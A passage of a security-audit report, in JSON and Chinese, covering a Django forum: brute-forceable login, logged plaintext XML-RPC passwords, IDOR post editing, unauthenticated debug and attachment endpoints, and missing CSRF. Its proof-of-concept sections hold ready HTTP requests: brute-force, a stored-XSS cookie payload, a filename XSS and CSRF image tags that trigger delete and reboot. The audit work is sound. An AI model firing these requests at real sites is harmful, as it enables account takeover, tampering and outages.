+    "title": "登录/AJAX 登录接口无速率限制或账户锁定，可无限次在线爆破口令",
+    "evidence": [
+      {
+        "path": "app/account/views.py",
+        "line": 227,
+        "end_line": 246,
+        "quote": "@render_to(\"account/ajax_login.html\")\ndef ajax_login (request):\n\n    if request.method != \"POST\":\n        return HttpResponse(\"ajax_login: Just for POST!\")\n\n    username = request.POST.get(\"username\", None)\n    password = request.POST.get(\"password\", None)\n    from account import authenticate,login\n    user = authenticate(username=username, password=password)\n    if user is not None:\n        if user.is_active:\n            login(request, user)\n            if request.session.test_cookie_worked():\n                request.session.delete_test_cookie()\n            return {}\n        else:\n            return HttpResponseForbidden(u'用户未被激活，请联系管理员： ylinux.admin@gmail.com')\n    else:\n        return { \"error\": \"用户名或密码错误\" }"
+      },
+      {
+        "path": "app/account/views.py",
+        "line": 26,
+        "end_line": 40,
+        "quote": "    if request.method == \"POST\":\n        form = AuthenticationForm(data=request.POST)\n        if form.is_valid():\n            username = form.cleaned_data[\"username\"]\n            password = form.cleaned_data[\"password\"]\n            from account import authenticate,login\n            user = authenticate(username=username, password=password)\n            if user is not None:\n                if user.is_active:\n                    login(request, user)\n                    if request.session.test_cookie_worked():\n                        request.session.delete_test_cookie()\n                        return HttpResponseRedirect(request.session.get('login_redirect_url','/') or '/')\n                else:\n                    return HttpResponseForbidden(u'用户未被激活，请联系管理员： ylinux.admin@gmail.com')"
+      },
+      {
+        "path": "app/account/backends.py",
+        "line": 19,
+        "end_line": 25,
+        "quote": "    def authenticate(self, username=None, password=None):\n        try:\n            user = User.objects.get(username=username)\n            if user.check_password(password):\n                return user\n        except User.DoesNotExist:\n            return None"
+      }
+    ],
+    "poc": "1) 确认无限速代码：search 在 app/**/*.py 中对 `rate|throttle|captcha|lockout|failed|attempt|limit` 零匹配；User 模型（app/account/models.py:151-202）无 failed_attempts/last_attempt 字段。\n2) 只读确认入口存在：GET /account/login/ → 200 并返回含 username/password 的 POST 表单；/account/login/ajax/ 为 AJAX 登录端点（ymedia/js/ylinux.js 的 ajax_create_login 调用）。\n3) 未认证状态下可无限次提交：\n```\nPOST /account/login/ajax/ HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\nusername=admin&password=guess1\n```\n反复请求均返回同样的 error 文案，无递增延迟/锁定/验证码。\n4) 额外区分：AuthenticationForm.clean() 对未激活账户报“此账户未激活！”，对密码错误报“用户名或者密码不正确”，并可据此判定账户是否存在且已激活。",
+    "verification": {
+      "artifact": "http_probe 证据：GET /account/login/ -> 200（登录表单存在）；search 零匹配结果",
+      "method": "代码审查（全局 search 无限速关键词 + 阅读 login/ajax_login/ModelBackend）+ http_probe 确认登录表单可达",
+      "observed": "search `rate|throttle|captcha|lockout|failed|attempt|limit` 在 app/**/*.py 无任何匹配；app/account/views.py:227-246 的 ajax_login 仅调 authenticate 后返回文案，无计数/延迟/锁定。运行侧 GET /account/login/ 返回 HTTP 200 并包含 `id=\"id_username\" name=\"username\"` 与 password 输入框（登录表单可达）。未实际提交爆破请求（工具不允许 POST 写请求）。",
+      "status": "partially_verified"
+    },
+    "id": "F-007",
+    "dynamic_evidence": "",
+    "cvss_score": 7.1
+  },
+  {
+    "category": "authentication",
+    "confidence": "high",
+    "cwe": "CWE-798",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "High — 需要特定条件或竞争窗口",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "High — 大量敏感数据泄露",
+      "I": "Low — 数据可被部分修改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:L/A:N",
+    "severity": "medium",
+    "summary": "凭据以明文传输与记录（ASVS V2.4.4）：(1) lib/ylinux_xmlrpc.py 每个方法都把 username/password 作为普通 XML-RPC 参数传入（has_auth(user, passwd)、metaWeblog 的 user/passwd），无 HTTPS 强制（站点为明文 HTTP）；(2) settings.py:162 设置 XMLRPC_DEBUG=True，lib/django_xmlrpc/views.py:82-83 在 DEBUG 下 `print request.raw_post_data`，每次 XML-RPC 调用的完整请求体（含明文口令）都会被打印到 Apache/FastCGI 错误日志；:88-89 还会把响应体打印入日志。",
+    "source": "XML-RPC 请求体（user / passwd 参数）",
+    "sink": "lib/django_xmlrpc/views.py:82-83 `print request.raw_post_data`（XMLRPC_DEBUG=True 生效）+ lib/ylinux_xmlrpc.py:39-45 has_auth()",
+    "preconditions": "需使用 XML-RPC 接口（任何能调用的客户端），且生产配置保留 XMLRPC_DEBUG=True",
+    "impact": "明文口令会落入 Web 服务器错误日志（运维/其他租户可读，且常被日志采集与备份系统搬运），导致凭据泄露与账户接管；即使不靠日志，明文 HTTP 上的 XML-RPC 凭据也可被同网络嗅探。",
+    "remediation": "关闭 XMLRPC_DEBUG 或改为不输出请求体的日志并对敏感参数脱敏；XML-RPC 强制 HTTPS；改用 HMAC 签名或短期 token 认证，避免每次调用重复发送口令。",
+    "title": "XML-RPC 凭据明文传输，且 XMLRPC_DEBUG=True 将含明文口令的请求体 print 入服务端日志",
+    "evidence": [
+      {
+        "path": "lib/django_xmlrpc/views.py",
+        "line": 81,
+        "end_line": 90,
+        "quote": "    if request.method == \"POST\":\n        if DEBUG:\n            print request.raw_post_data\n        try:\n            response = HttpResponse(content_type='text/xml')\n            response.write(\n                xmlrpcdispatcher._marshaled_dispatch(request.raw_post_data))\n            if DEBUG:\n                print response\n            return response"
+      },
+      {
+        "path": "lib/ylinux_xmlrpc.py",
+        "line": 39,
+        "end_line": 45,
+        "quote": "def has_auth(user, passwd):\n\n    user = authenticate(username=user, password=passwd)\n    if user is not None:\n        return True\n    else:\n        return False"
+      },
+      {
+        "path": "settings.py",
+        "line": 161,
+        "end_line": 162,
+        "quote": "# XML-RPC Public interface for YLinux\nXMLRPC_DEBUG=True"
+      },
+      {
+        "path": "lib/django_xmlrpc/views.py",
+        "line": 58,
+        "end_line": 59,
+        "quote": "# We create a local DEBUG variable from the data in settings.\nDEBUG = hasattr(settings, 'XMLRPC_DEBUG') and settings.XMLRPC_DEBUG"
+      }
+    ],
+    "poc": "1) 代码证据：settings.py:162 `XMLRPC_DEBUG=True`；lib/django_xmlrpc/views.py:59 `DEBUG = hasattr(settings,'XMLRPC_DEBUG') and settings.XMLRPC_DEBUG`；:82-83 `if DEBUG: print request.raw_post_data`。\n2) 实际发起一次带凭据的 XML-RPC 调用（演示用，未执行）：\n```\nPOST /xmlrpc/ HTTP/1.1\nContent-Type: text/xml\n\n<?xml version=\"1.0\"?><methodCall><methodName>metaWeblog.getRecentPosts</methodName>\n<params><param><value><int>1</int></value></param>\n<param><value><string>alice</string></value></param>\n<param><value><string>PlainTextPass</string></value></param>\n<param><value><int>5</int></value></param></params></methodCall>\n```\n3) 结果：响应 200 XML；同时在 FastCGI/Apache 错误日志中出现整包 `<string>PlainTextPass</string>` 明文。\n4) 同样地，URL 拼接的用户名/密码也存在于客户端脚本 scripts/ylinux-client.py 的命令行参数（-u/-p）中，易入 shell history。",
+    "verification": {
+      "artifact": "http_probe 证据：GET /xmlrpc/ -> 200（端点可达）；settings.py:162 与 lib/django_xmlrpc/views.py:82-83 静态证据",
+      "method": "代码审查（settings + django_xmlrpc/views.py 的 print 分支 + ylinux_xmlrpc 的参数设计）+ http_probe 确认 /xmlrpc/ 端点对外可达",
+      "observed": "已确认 settings.py:162 `XMLRPC_DEBUG=True`、lib/django_xmlrpc/views.py:59 将其读为模块级 DEBUG（import 时求值，故始终为 True）、:82-83 在 POST 分支无条件 `print request.raw_post_data`。运行侧 GET /xmlrpc/ 返回 HTTP 200 并展示 XML-RPC Service 方法清单页。未实际发送含口令的 POST（工具不允许写请求），也未读取服务器日志。",
+      "status": "partially_verified"
+    },
+    "id": "F-008",
+    "dynamic_evidence": "",
+    "cvss_score": 6.4
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-639",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "Low — 需要普通用户权限",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:N",
+    "severity": "high",
+    "summary": "对象级授权缺失（ASVS V4.2.1 / IDOR）：app/wiki/views.py:447-467 的 editPostAJAX 只有 @login_required，没有任何归属比较（同文件其他三个入口 edit_topic:217、manage_topic:242、del_post:277 都写了 `if obj.user != request.user: return HttpResponseForbidden(...)`）。只要登录就能用任意 postID 读写任意用户的 Post：GET 返回 post 原文，POST 直接把 request.POST['body'] 写入 post.body 并 save()。同时未调用 topic.catalog.has_access()，受限目录内的帖子同样可被修改。",
+    "source": "URL 中的 postID 参数（递增整数）+ POST body 参数",
+    "sink": "app/wiki/views.py:449-460 editPostAJAX() 直接 `post.body = post_body; post.save()` 而无归属校验",
+    "preconditions": "需一个普通登录账户（可自行注册激活）",
+    "impact": "任意登录用户可篡改全站任意帖子内容（含他人回复、管理员公告），可插入恶意内容（markup='none' 时直接存 HTML）实现存储型 XSS，并可借 GET 分支读取受限目录内的帖子正文。",
+    "remediation": "在 editPostAJAX 开头加入与同文件其他视图一致的归属判定：`if post.user != request.user and not request.user.has_perm('ydata.edit_topic'): return HttpResponseForbidden(...)`；补上 `if not post.topic.catalog.has_access(request.user): return HttpResponseForbidden(...)`；建议把归属校验抽象为可复用装饰器，避免逐个视图遗漏。",
+    "title": "wiki.editPostAJAX 缺少所有权校验，任意登录用户可修改任意帖子（IDOR）",
+    "evidence": [
+      {
+        "path": "app/wiki/views.py",
+        "line": 447,
+        "end_line": 460,
+        "quote": "@login_required\n@render_to('wiki/editPostAJAX.html')\ndef editPostAJAX(request, postID):\n\n    post = get_object_or_404(Post, pk = postID)\n\n    if request.method == 'GET':\n        return {'method': 'GET', 'post': post}\n\n    post_body = request.POST.get('body', None)\n    if not post_body:\n        return HttpResponse(u'error: No contents found!')\n    post.body = post_body\n    post.save()"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 215,
+        "end_line": 218,
+        "quote": "    topic = get_object_or_404(Topic, pk=id)\n\n    if topic.user != request.user:\n        return HttpResponseForbidden('<h1>您没有这个权限！</h1>')"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 274,
+        "end_line": 280,
+        "quote": "    post = get_object_or_404 (Post, pk=id)\n    t_id = post.topic.id\n\n    if post.user != request.user:\n        return HttpResponseForbidden('<h1>您没有这个权限！</h1>')\n\n    post.delete()"
+      }
+    ],
+    "poc": "1) 静态对比（同文件内对照）：edit_topic:217 与 del_post:277 都有 `if post.user != request.user` 归属校验；editPostAJAX:447-467 只有 @login_required，无任何比较。\n2) 只读确认端点保护级别：\n```\nGET /wiki/post/1/editAJAX/ HTTP/1.1\n```\n实测返回 302 → `location: /account/login/?next=/wiki/post/1/editAJAX/`，证明仅过 @login_required 一层。\n3) 登录低权账户后越权修改：\n```\nPOST /wiki/post/1/editAJAX/ HTTP/1.1\nCookie: sessionid=<lowpriv_session>\nContent-Type: application/x-www-form-urlencoded\n\nbody=HACKED <script>alert(document.cookie)</script>\n```\n代码路径：get_object_or_404(Post, pk=1) → 无 ownership 判定 → post.body = 'HACKED...' → post.save()。\n4) 预期效果：响应不报错，随后 /wiki/post/1/ 展示被篡改内容；他人帖子被任意修改。",
+    "verification": {
+      "artifact": "http_probe 证据：GET /wiki/post/1/editAJAX/ -> 302 → /account/login/?next=/wiki/post/1/editAJAX/",
+      "method": "代码审查（read_file 通读 app/wiki/views.py）+ http_probe 确认端点仅受登录保护",
+      "observed": "app/wiki/views.py:447-467 的 editPostAJAX 只有 @login_required，post 通过 get_object_or_404(Post, pk=postID) 直接取回，没有任何 `post.user != request.user` 比较（对比 :217、:242、:277 三处均存在）。运行侧 http_probe：GET /wiki/post/1/editAJAX/ 返回 HTTP 302、location 为 http://192.168.229.128:8001/account/login/?next=/wiki/post/1/editAJAX/，证实端点存在且仅受 @login_required 阻挡。未以登录身份 POST 验证（工具不允许写请求）。",
+      "screenshot": "evidence/http_probe_editPostAJAX_302.txt",
+      "screenshot_caption": "http_probe 文本证据：GET /wiki/post/1/editAJAX/ 返回 302 重定向到 /account/login/?next=...，证明视图仅受 @login_required 保护（本环境工具集无浏览器截图能力，以探测器原文代替截图）",
+      "status": "partially_verified"
+    },
+    "id": "F-009",
+    "dynamic_evidence": "",
+    "cvss_score": 7.1
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-306",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:H/A:N",
+    "severity": "high",
+    "summary": "调试残留视图缺少功能级授权（ASVS V4.1.1）：app/ylab/views.py 的三个视图（:18 time、:24 upload_single_file、:37 update_post_profile）完全没有 @login_required / @permission_required 装饰器。其中 update_post_profile 会遍历 Post 全表并把 touser/updated 回写（全站数据库写操作），upload_single_file 接受任意文件上传并把用户可控的文件名原样拼入返回的 <script> 片段，time 则直接返回调试脚本与服务器时间。三个 URL（/lab/time、/lab/uploadsf、/lab/update_post_profile）巳对外暴露且无任何拦截。",
+    "source": "匿名 HTTP 请求（GET /lab/time 与 POST /lab/update_post_profile）",
+    "sink": "app/ylab/views.py:37-48 update_post_profile()（全表写）与 :24-34 upload_single_file()（无认证上传）",
+    "preconditions": "无（匿名）",
+    "impact": "任何匿名访问者可反复触发全表 Post 重写（绕过正常业务逻辑使 touser/updated 失真、引发大量写库），并可无认证上传文件（占满磁盘/写文件），文件名还被无转义地注入返回的 iframe 回调脚本。",
+    "remediation": "删除 app/ylab 整个调试 app 及其 urls.py 中的 include；若必须保留，至少加 @login_required + @permission_required('...') 且仅在 DEBUG 下注册路由；upload_single_file 应对文件名做 basename 与白名单校验，并输出时转义。",
+    "title": "/lab/* 调试视图全部无认证，匿名可触发全表 Post 重写与任意文件上传",
+    "evidence": [
+      {
+        "path": "app/ylab/views.py",
+        "line": 18,
+        "end_line": 34,
+        "quote": "def time(request):\n    js = u'<script type=\"text/javascript\">parent.ajax_callback(0);parent.createUploadForm()</script>'\n    current = datetime.datetime.now()\n    return HttpResponse(`current` + js)"
+      },
+      {
+        "path": "app/ylab/views.py",
+        "line": 24,
+        "end_line": 35,
+        "quote": "def upload_single_file(req):\n    ''' 仅仅处理上传的文件中的第一个 '''\n\n    if req.method != 'POST':\n        return HttpResponse(\"Just for POST test!\")\n\n    url = '/ydata/attachement/3'\n    attachment = req.FILES.values()[0]\n    innerHTML = u'<span><a href=\"%s\">%s</a>， %s， <a href=\"%s/delete\">删除</a></span>' % (url, attachment.name, attachment.size, url)\n    r = u'<script type=\"text/javascript\">window.parent.AfterSubmit(%s);</script>' % innerHTML\n    return HttpResponse(r)"
+      },
+      {
+        "path": "app/ylab/views.py",
+        "line": 37,
+        "end_line": 48,
+        "quote": "def update_post_profile(req):\n    \n    posts = Post.objects.all()\n    for p in posts:\n        if p.parent:\n            p.touser = p.parent.user\n        else:\n            p.touser = p.topic.user\n        p.updated = p.created\n        p.save()\n\n    return HttpResponse(u'更新 posts 完成!')"
+      },
+      {
+        "path": "app/ylab/urls.py",
+        "line": 5,
+        "end_line": 9,
+        "quote": "urlpatterns = patterns('ylab.views',\n    url(r'^time$', 'time', name='time'),\n    url(r'^uploadsf$', 'upload_single_file', name='uploadsf'),\n    url(r'^update_post_profile$', 'update_post_profile', name='update_post_profile'),\n)"
+      }
+    ],
+    "poc": "1) 匿名只读验证（已实际执行）：\n```\nGET /lab/time HTTP/1.1\nHost: <target>\n```\n实测返回 HTTP 200，响应体：\n```\ndatetime.datetime(2026, 12, 31, 0, 51, 4, 519290)<script type=\"text/javascript\">parent.ajax_callback(0);parent.createUploadForm()</script>\n```\n说明该视图无需任何认证即可访问（且泄露了服务器当前时间）。\n2) 全表写操作（已静态确认，未实际执行以防破坏）：\n```\nGET /lab/update_post_profile HTTP/1.1\n```\n代码路径：Post.objects.all() → 逐条 p.touser = ...; p.updated = p.created; p.save() → 返回“更新 posts 完成!”。\n3) 无认证上传（已静态确认）：\n```\nPOST /lab/uploadsf HTTP/1.1\nContent-Type: multipart/form-data; boundary=---\n\n---\\r\\nContent-Disposition: form-data; name=\"f\"; filename=\"<img src=x onerror=alert(1)>.txt\"\\r\\n...\n```\n响应把 attachment.name 未转义拼入 `<script>window.parent.AfterSubmit(<span><a ...>NAME</a>...)</script>`。",
+    "verification": {
+      "artifact": "http_probe 证据日志：GET /lab/time -> 200（未登录）",
+      "method": "http_probe 只读 GET 实测 + 代码审查（app/ylab/views.py 与 urls.py）",
+      "observed": "实测 GET /lab/time 返回 HTTP 200、content-type: text/html，响应体为 `datetime.datetime(2026, 12, 31, 0, 51, 4, 519290)<script type=\"text/javascript\">parent.ajax_callback(0);parent.createUploadForm()</script>`（无任何登录重定向，证实匿名可达）。代码侧确认 app/ylab/views.py 三个视图均无 @login_required/@permission_required 装饰器（对比 app/ydata/views.py:31 与 app/admin/views.py 均有装饰器）。未执行 /lab/update_post_profile（被工具的状态变更保护规则拦截，且会破坏全县数据）。",
+      "screenshot": "evidence/http_probe_lab_time_200.txt",
+      "screenshot_caption": "http_probe 文本证据：匿名 GET /lab/time 返回 200 与调试脚本（工具集无浏览器截图能力，以探测器原文代替）",
+      "status": "verified"
+    },
+    "id": "F-010",
+    "dynamic_evidence": "",
+    "cvss_score": 8.1
+  },
+  {
+    "category": "csrf",
+    "confidence": "high",
+    "cwe": "CWE-352",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "Required — 需要受害者主动操作（如点击链接、访问页面）",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "High — 服务完全不可用"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:H/A:H",
+    "severity": "critical",
+    "summary": "全站无 CSRF 防护（ASVS V4.3.1）：(1) settings.py:98-104 的 MIDDLEWARE_CLASSES 只有 CommonMiddleware、自研 SessionMiddleware、自研 AuthenticationMiddleware，**没有 CsrfViewMiddleware**（全局搜索 csrf 只有 django_xmlrpc 的 @csrf_exempt，无任何 CSRF 中间件）；(2) 全仓库 21 个 POST 表单中只有 templates/wiki/ajax_add_topic.html:56 一处 {% csrf_token %}（全局搜索仅此 1 条）；(3) 更严重的是大量状态变更端点不限制 HTTP 方法，直接用 GET 即可触发：/wiki/topic/<id>/{delete,recycled,hidden,disable_recycled,disable_hidden}/、/wiki/post/<id>/delete/、/admin/{permission,group,user,catalog}/<id>/del、/admin/reboot/（os.system killall）、/admin/update_bbs/、/admin/push_news/、/admin/user/email2all/。",
+    "source": "跨站请求（受害者浏览器里的隐藏表单 / <img src> 等）",
+    "sink": "settings.py:98-104 未启用 CsrfViewMiddleware；app/wiki/urls.py:34-40 与 app/admin/urls.py:16,24,33,41,47,50-52 的 GET 型删除/运维端点",
+    "preconditions": "受害者已登录（管理员会话时危害最大）；攻击者需能诱导受害者访问恶意页面或图片",
+    "impact": "攻击者可以受害者（包括管理员）身份：删除其主题/帖子、重启 Web 服务（killall）、全表刷新、给全体用户群发邮件、删目录/组/用户；结合 /admin/reboot/ 的 os.system 调用可直接影响服务可用性。",
+    "remediation": "在 MIDDLEWARE_CLASSES 中启用 'django.middleware.csrf.CsrfViewMiddleware'，所有 POST 表单加 {% csrf_token %}；将 delete/hidden/recycled/reboot/update_bbs 等状态变更改为 POST（或 DELETE）并在视图内校验 request.method；引入 Django 的 @require_POST / @csrf_protect。",
+    "title": "全站未启用 CSRF 中间件，且删除/运维端点均为 GET 可触发（含 reboot 命令执行）",
+    "evidence": [
+      {
+        "path": "settings.py",
+        "line": 98,
+        "end_line": 104,
+        "quote": "MIDDLEWARE_CLASSES = (\n    'django.middleware.common.CommonMiddleware',\n#    'django.contrib.sessions.middleware.SessionMiddleware',\n#    'django.contrib.auth.middleware.AuthenticationMiddleware',\n    'ylinux.app.sessions.middleware.SessionMiddleware',\n    'ylinux.app.account.middleware.AuthenticationMiddleware',\n)"
+      },
+      {
+        "path": "app/wiki/urls.py",
+        "line": 33,
+        "end_line": 40,
+        "quote": "    # Delete Topic : /前缀/topic/<topic-id>/delete/\n    url(r'^topic/(?P<id>\\d+)/delete/$', 'manage_topic', {'type':'delete'}, name='del_topic'),\n    url(r'^topic/(?P<id>\\d+)/recycled/$', 'manage_topic', {'type':'recycled'}, name='recycled_topic'),\n    url(r'^topic/(?P<id>\\d+)/hidden/$', 'manage_topic', {'type':'hidden'}, name='hidden_topic'),\n    url(r'^topic/(?P<id>\\d+)/disable_recycled/$', 'manage_topic', {'type':'disable_recycled'}, name='disable_recycled_topic'),\n    url(r'^topic/(?P<id>\\d+)/disable_hidden/$', 'manage_topic', {'type':'disable_hidden'}, name='disable_hidden_topic'),\n\n    url(r'^post/(?P<id>\\d+)/delete/$', 'del_post', name='del_post'),"
+      },
+      {
+        "path": "app/admin/urls.py",
+        "line": 49,
+        "end_line": 52,
+        "quote": "    # 危险！\n    url(r'^reboot/$', 'reboot'),\n\n    url(r'^update_bbs/$', 'update_bbs'),\n)"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 237,
+        "end_line": 241,
+        "quote": "@login_required\ndef manage_topic (request, id, type=None):\n\n    topic = get_object_or_404 (Topic, pk=id)\n\n    if topic.user != request.user:\n        return HttpResponseForbidden('<h1>您没有这个权限！</h1>')"
+      }
+    ],
+    "poc": "1) 无 CSRF 中间件：全局 search `csrf` 只在 lib/django_xmlrpc/views.py 出现（@csrf_exempt），settings.py:98-104 的 MIDDLEWARE_CLASSES 不含 CsrfViewMiddleware；全局 search `csrf_token` 只命中 1 处（templates/wiki/ajax_add_topic.html:56）。\n2) 受害者登录后访问攻击者页面即触发（GET 型状态变更）：\n```html\n<!-- 位于攻击者站点的页面 -->\n<img src=\"http://<target>/wiki/topic/5/delete/\">\n<img src=\"http://<target>/wiki/post/12/delete/\">\n<img src=\"http://<target>/admin/reboot/\">\n<img src=\"http://<target>/admin/update_bbs/\">\n```\n3) 代码路径：app/wiki/urls.py:34 把 /wiki/topic/<id>/delete/ 直接映射到 manage_topic(type='delete')，而 manage_topic（app/wiki/views.py:237-268）只看 topic.user == request.user，不看 request.method 也不校验 CSRF token → 删除成功。\n4) /admin/reboot/（app/admin/views.py:358-365）只受 @permission_required('ydata.delete_catalog') 约束，无 CSRF token 也无方法限制，管理员会话下可被跨站触发执行 os.system('killall -u <user>')。",
+    "verification": {
+      "artifact": "search 结果：全局 csrf 仅 4 条（django_xmlrpc）+ csrf_token 仅 templates/wiki/ajax_add_topic.html:56；settings.py:98-104 MIDDLEWARE_CLASSES 原文",
+      "method": "代码审查（search 全局 csrf/csrf_token + read_file settings.py 与 wiki/admin urls.py）+ 尝试 http_probe（被状态变更保护规则拦截）",
+      "observed": "search `csrf` 全局仅 4 条（均在 lib/django_xmlrpc/views.py，为 @csrf_exempt），settings.py:98-104 的 MIDDLEWARE_CLASSES 不含 CsrfViewMiddleware；search `csrf_token` 仅命中 templates/wiki/ajax_add_topic.html:56 一条（全站表单无一例外）。app/wiki/urls.py:34-40 与 app/admin/urls.py:49-52 确认状态变更路由无方法限制。尝试 GET /wiki/topic/1/delete/ 时被工具的“状态变更保护规则”拒绝（本身也印证该类 GET 会改数据）；未实际执行跨站请求。",
+      "screenshot": "evidence/csrf_settings_middleware.txt",
+      "screenshot_caption": "search 与 settings.py 原文证据：MIDDLEWARE_CLASSES 无 CSRF 中间件，全站仅 1 处 csrf_token",
+      "status": "partially_verified"
+    },
+    "id": "F-011",
+    "dynamic_evidence": "",
+    "cvss_score": 9.5
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-306",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "High — 大量敏感数据泄露",
+      "I": "None — 不影响完整性",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N",
+    "severity": "high",
+    "summary": "文件/资源访问控制缺失（ASVS V4.4.2）：(1) app/ydata/views.py:101-105 show_attachment 与 :117-149 download_attachment 完全没有认证/授权装饰器（同文件 upload_single_file:31 与 remove_attachment:109 都有 @login_required），任何匿名者只需枚举 attachment id 即可查看附件信息与下载文件；(2) urls.py:59-63 在 DEBUG=True 下把 /ymedia/(?P<path>.*) 交给 django.views.static.serve(document_root=MEDIA_ROOT, show_indexes=True)，实测 /ymedia/、/ymedia/ydata/、/ymedia/ydata/topics/ 均返回目录索引页，直接列出全部主题正文文件（.src 未渲染原文 + .html）——因主题正文设计为“不入库、存盘”（ydata/models.py body_path），这等于绕过全部阅读权限控制。",
+    "source": "URL 中的 attachment id（递增整数）与 /ymedia/ 静态路径",
+    "sink": "app/ydata/views.py:101-105 show_attachment()、:117-149 download_attachment()（无任何装饰器）；urls.py:59-63 show_indexes=True",
+    "preconditions": "无（匿名即可）",
+    "impact": "匿名下载全站任意附件（可能含用户上传的敏感文件）并读取全站主题正文原文；叠加上传目录与静态资源同源（MEDIA_URL='/ymedia/'），攻击者上传的文件也以同一前缀对外。",
+    "remediation": "为 show_attachment/download_attachment 加上 @login_required，并在视图内校验 attachment.topic.catalog.has_access(request.user) 与 attachment.user == request.user（下载非公开附件时）；关闭 show_indexes（仅对特定静态子目录提供服务），生产环境把用户上传目录与静态资源目录分开且禁止目录索引与执行。",
+    "title": "附件查看/下载端点无认证，且 /ymedia/ 上传目录开启 show_indexes，可匿名下载全站附件与主题正文",
+    "evidence": [
+      {
+        "path": "app/ydata/views.py",
+        "line": 101,
+        "end_line": 105,
+        "quote": "@render_to('ydata/attachment.html')\ndef show_attachment(req, id):\n    ''' 显示指定 id 的附件信息 '''\n    attachment = get_object_or_404(Attachment,pk=id)    \n    return {'attachment': attachment}"
+      },
+      {
+        "path": "app/ydata/views.py",
+        "line": 117,
+        "end_line": 127,
+        "quote": "def download_attachment(request, id):\n\n    a = get_object_or_404(Attachment,pk=id)\n\n    a.dtimes += 1\n    a.save()\n\n    print a.get_absolute_path()\n    f = open(a.get_absolute_path())\n    response = HttpResponse(f.read())\n    f.close()"
+      },
+      {
+        "path": "app/ydata/urls.py",
+        "line": 6,
+        "end_line": 9,
+        "quote": "    url(r'^uploadsf/(?P<id>\\d+)/$', 'upload_single_file', name='uploadsf'),\n    url(r'^attachment/(?P<id>\\d+)/$', 'show_attachment', name='show_attachment'),\n    url(r'^attachment/(?P<id>\\d+)/remove/$', 'remove_attachment', name='delete_attachment'),\n    url(r'^attachment/(?P<id>\\d+)/download/$', 'download_attachment', name='download_attachment'),"
+      }
+    ],
+    "poc": "1) 实测（已执行，只读 GET）——上传/静态同源目录可列：\n```\nGET /ymedia/ydata/topics/ HTTP/1.1\nHost: <target>\n```\n返回 HTTP 200，页面 `<h1>Index of ydata/topics/</h1>`，直接列出 `1.src, 1.html, 2.src, 2.html, ... 20.src, 20.html`。\n2) 继续读取任意主题正文源码（已执行）：\n```\nGET /ymedia/ydata/topics/1.src HTTP/1.1\n```\n返回 HTTP 200，content-type: application/x-wais-source，响应体为 `<script>document.title='TOPICXSS'</script>`（原始正文源码，不需任何登录）。\n3) 附件下载端点无认证（代码确认）：\n```\nGET /ydata/attachment/1/download/\n```\napp/ydata/views.py:117-127 只调 get_object_or_404(Attachment,pk=id) 后 `f = open(a.get_absolute_path()); response = HttpResponse(f.read())`，无任何装饰器。该 URL 被工具的状态变更保护规则拦截（因 a.dtimes+=1 会写库），未实际请求；但状态变更保护规则本身也确认它会改数据库，侧面印证端点存在。\n4) /ymedia/ 目录索引（已执行）：GET /ymedia/ → 200，`Index of /` 列出 bbs/ themes/ images/ js/ 1g1gasset/ ydata/。",
+    "verification": {
+      "artifact": "http_probe 证据日志：/ymedia/ -> 200 (Index of /)、/ymedia/ydata/ -> 200、/ymedia/ydata/topics/ -> 200 (Index of ydata/topics/ 列出 1.src..20.html)、/ymedia/ydata/topics/1.src -> 200 正文源码",
+      "method": "http_probe 只读 GET 实测（目录索引 + 正文文件直读）+ 代码审查（ydata/views.py 装饰器对比）",
+      "observed": "实测：GET /ymedia/ → 200 `Index of /`；GET /ymedia/ydata/ → 200 `Index of ydata/`；GET /ymedia/ydata/topics/ → 200 `Index of ydata/topics/`，列出 1.src/1.html…；GET /ymedia/ydata/topics/1.src → 200，content-type: application/x-wais-source，响应体 `<script>document.title='TOPICXSS'</script>`。代码侧确认 app/ydata/views.py:101 show_attachment 与 :117 download_attachment 无任何 @login_required（而上行 :31 upload_single_file、:109 remove_attachment 均有）。/ydata/attachment/<id>/download/ 因会写库（a.dtimes+=1）被工具保护规则拦截，未实际请求。",
